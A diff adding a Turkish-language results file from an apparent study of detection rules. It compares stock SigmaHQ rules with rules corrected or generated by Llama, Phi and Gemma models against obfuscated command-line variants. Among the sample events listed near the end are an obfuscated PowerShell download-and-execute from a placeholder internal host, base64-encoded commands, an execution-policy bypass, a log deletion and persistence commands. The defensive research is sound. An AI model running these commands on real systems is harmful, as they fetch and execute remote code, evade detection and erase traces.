@@ -1,0 +1,54 @@
+Olcut-niyet uyusmazligi (sayima girmez):
+   w030 powershell_encode ['zincir'] hedef -> kapsam_disi | kodlanmis komut parametresi yok | powershell.exe -c "hostname; powershell -EncodedCommand dwBoAG8AYQBtAGkAIAAvAGEA
+   w049 sysinternals_sysmon_config_update ['kodlama'] hedef -> kapsam_disi | Sysmon degil | m.exe -c C:\t\s.xml
+   w068 cmd_del_execution ['kodlama'] hedef -> kapsam_disi | del/erase komutu yok | cmd.exe /c d^el /f /q C:\temp\iz.log
+
+Olay sayisi (kural sayisi):
+   eslestirilmis v2: {'temel': '17 (17)', 'sira': '14 (14)', 'harf': '17 (17)', 'yol': '17 (17)', 'bosluk': '17 (17)', 'kodlama': '15 (15)', 'zincir': '4 (4)'}
+   v1+v2: {'temel': '17 (17)', 'sira': '19 (14)', 'harf': '28 (17)', 'yol': '24 (17)', 'bosluk': '22 (17)', 'kodlama': '24 (15)', 'zincir': '5 (4)', 'benzer_zararsiz': '50 (17)'}
+
+== Eslestirilmis v2: duyarlilik (temel sutunuyla karsilastirin); parantez: kural sayisi
+                                  temel         sira         harf          yol       bosluk      kodlama       zincir
+  Hazir SigmaHQ              1.000 (17)   0.929 (14)   1.000 (17)   1.000 (17)   1.000 (17)   0.467 (15)    1.000 (4)
+  Llama duzeltme             0.553 (13)   0.559 (12)   0.553 (13)   0.553 (13)   0.557 (13)   0.368 (11)    0.526 (4)
+  Llama uretim               0.576 (17)   0.569 (14)   0.576 (17)   0.510 (17)   0.576 (17)   0.131 (15)    0.420 (4)
+  Phi duzeltme               0.522 (12)   0.547 (11)   0.522 (12)   0.522 (12)   0.522 (12)   0.253 (10)    0.375 (4)
+  Gemma duzeltme             0.640 (12)   0.632 (11)   0.640 (12)   0.640 (12)   0.640 (12)   0.410 (10)    0.531 (4)
+  Phi-LoRA duzeltme          0.626 (13)   0.616 (12)   0.626 (13)   0.626 (13)   0.626 (13)   0.292 (11)    0.478 (4)
+  Phi-LoRA uretim            0.549 (17)   0.572 (14)   0.549 (17)   0.548 (17)   0.544 (17)   0.153 (15)    0.458 (4)
+  Llama-LoRA duzeltme        0.854 (13)   0.765 (12)   0.854 (13)   0.854 (13)   0.854 (13)   0.399 (11)    0.917 (4)
+  Llama-LoRA uretim          0.588 (17)   0.563 (14)   0.588 (17)   0.562 (17)   0.549 (17)   0.393 (15)    0.417 (4)
+
+== v1+v2: duyarlilik; son sutun: benzer zararsiz komutlarda yanlis alarm orani
+                                  temel         sira         harf          yol       bosluk      kodlama       zincir benzer_zarar
+  Hazir SigmaHQ              1.000 (17)   0.929 (14)   1.000 (17)   1.000 (17)   1.000 (17)   0.567 (15)    1.000 (4)   0.078 (17)
+  Llama duzeltme             0.553 (13)   0.559 (12)   0.544 (13)   0.548 (13)   0.550 (13)   0.402 (11)    0.526 (4)   0.320 (13)
+  Llama uretim               0.576 (17)   0.561 (14)   0.576 (17)   0.501 (17)   0.570 (17)   0.154 (15)    0.420 (4)   0.220 (17)
+  Phi duzeltme               0.522 (12)   0.537 (11)   0.504 (12)   0.517 (12)   0.505 (12)   0.298 (10)    0.375 (4)   0.289 (12)
+  Gemma duzeltme             0.640 (12)   0.632 (11)   0.624 (12)   0.618 (12)   0.624 (12)   0.501 (10)    0.531 (4)   0.329 (12)
+  Phi-LoRA duzeltme          0.626 (13)   0.616 (12)   0.610 (13)   0.624 (13)   0.616 (13)   0.372 (11)    0.485 (4)   0.179 (13)
+  Phi-LoRA uretim            0.549 (17)   0.565 (14)   0.544 (17)   0.558 (17)   0.537 (17)   0.155 (15)    0.438 (4)   0.222 (17)
+  Llama-LoRA duzeltme        0.854 (13)   0.765 (12)   0.842 (13)   0.854 (13)   0.844 (13)   0.533 (11)    0.910 (4)   0.136 (13)
+  Llama-LoRA uretim          0.588 (17)   0.529 (14)   0.552 (17)   0.542 (17)   0.533 (17)   0.380 (15)    0.417 (4)   0.094 (17)
+
+== Eslestirilmis v2, ayni kurallar uzerinde: alt grup duyarliligi - temel duyarliligi
+  Hazir SigmaHQ                sira:-0.071     harf:+0.000      yol:+0.000   bosluk:+0.000  kodlama:-0.533   zincir:+0.000
+  Llama duzeltme               sira:-0.003     harf:+0.000      yol:+0.000   bosluk:+0.004  kodlama:-0.171   zincir:+0.000
+  Llama uretim                 sira:+0.000     harf:+0.000      yol:-0.066   bosluk:+0.000  kodlama:-0.440   zincir:+0.000
+  Phi duzeltme                 sira:+0.000     harf:+0.000      yol:+0.000   bosluk:+0.000  kodlama:-0.299   zincir:+0.000
+  Gemma duzeltme               sira:-0.036     harf:+0.000      yol:+0.000   bosluk:+0.000  kodlama:-0.225   zincir:+0.000
+  Phi-LoRA duzeltme            sira:-0.021     harf:+0.000      yol:+0.000   bosluk:+0.000  kodlama:-0.341   zincir:-0.011
+  Phi-LoRA uretim              sira:+0.012     harf:+0.000      yol:-0.001   bosluk:-0.005  kodlama:-0.376   zincir:+0.000
+  Llama-LoRA duzeltme          sira:-0.076     harf:+0.000      yol:+0.000   bosluk:+0.000  kodlama:-0.428   zincir:+0.042
+  Llama-LoRA uretim            sira:+0.016     harf:+0.000      yol:-0.026   bosluk:-0.039  kodlama:-0.170   zincir:+0.000
+
+Hazir kurallarin kacirdigi v2 olaylari:
+   schtasks_creation sira | schtasks /tn Bakim /sc daily /tr C:\t\b.exe /create
+   schtasks_creation kodlama | s.exe /create /tn Bakim /tr C:\t\b.exe /sc daily
+   powershell_encode kodlama | powershell.exe -NoProfile –enco dwBoAG8AYQBtAGkAIAAvAGEAbABsAA==
+   powershell_base64_invoke kodlama | powershell.exe -NoProfile –enco SQBuAHYAbwBrAGUALQBDAG8AbQBtAGEAbgBkACAALQBTAGMAcgBpAHAAdABCAGwAbwBj
+   powershell_set_policies_to_unsecure_level kodlama | powershell.exe –ep Bypass -File C:\t\k.ps1
+   powershell_download_iex kodlama | powershell.exe -c "I`EX (New-Object Net.WebClient).Down`loadString('http://10.0.0.5/a.ps1')"
+   sc_create_service kodlama | h.exe create Svc1 binPath= C:\t\s.exe start= auto
+   csc_susp_dynamic_compilation kodlama | d.exe /noconfig /out:C:\Users\ali\AppData\Local\Temp\x.dll C:\Users\ali\AppData\Local\Temp\x.cs
+   hostname_execution kodlama | a.exe
